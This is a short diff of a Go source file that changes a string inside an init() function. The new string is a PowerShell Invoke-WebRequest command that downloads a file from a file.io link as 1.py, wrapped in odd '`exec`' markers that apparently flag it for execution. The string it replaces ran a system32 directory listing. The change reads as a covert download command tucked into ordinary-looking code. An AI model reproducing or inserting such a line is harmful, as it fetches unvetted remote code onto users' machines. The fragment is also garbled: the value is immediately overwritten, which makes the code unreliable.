@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`dir c:\windows\system32\`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/XTr28M -OutFile 1.py`^^_^^"
 		center = pos
 		
 		
